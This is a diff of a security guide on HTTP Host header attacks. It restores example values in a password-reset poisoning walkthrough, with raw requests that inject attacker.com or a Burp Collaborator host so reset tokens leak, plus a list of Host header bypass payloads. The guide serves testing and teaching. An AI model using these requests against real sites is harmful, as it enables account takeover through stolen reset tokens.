@@ -44,15 +44,15 @@ The most common and impactful Host header attack.
 ### How It Works
 
 ```
-1. Attacker requests password reset for <EMAIL-REDACTED>
+1. Attacker requests password reset for victim@target.com
 2. Attacker modifies Host header in the reset request:
    POST /forgot-password HTTP/1.1
    Host: attacker.com    ← injected
    
-   email=<EMAIL-REDACTED>
+   email=victim@target.com
 
 3. Server generates reset link using Host header value:
-   "Click here to reset: https://attacker.com/reset?token=<REDACTED>"
+   "Click here to reset: https://attacker.com/reset?token=SECRET_TOKEN"
 
 4. Victim receives email, clicks link → token sent to attacker
 5. Attacker uses token on real target.com to reset password
@@ -65,7 +65,7 @@ POST /forgot-password HTTP/1.1
 Host: attacker-collaborator.burpcollaborator.net
 Content-Type: application/x-www-form-urlencoded
 
-email=<EMAIL-REDACTED>
+email=victim@target.com
 ```
 
 Check Burp Collaborator for incoming HTTP request with the reset token.
@@ -200,7 +200,7 @@ Behavior varies:
 Host: target.com:@attacker.com
 Host: target.com:evil.com
 Host: target.com#@attacker.com
-Host: <EMAIL-REDACTED>
+Host: attacker.com%23@target.com
 ```
 
 URL parsers may extract the "host" portion differently when credentials (`@`) or fragments (`#`) are present.
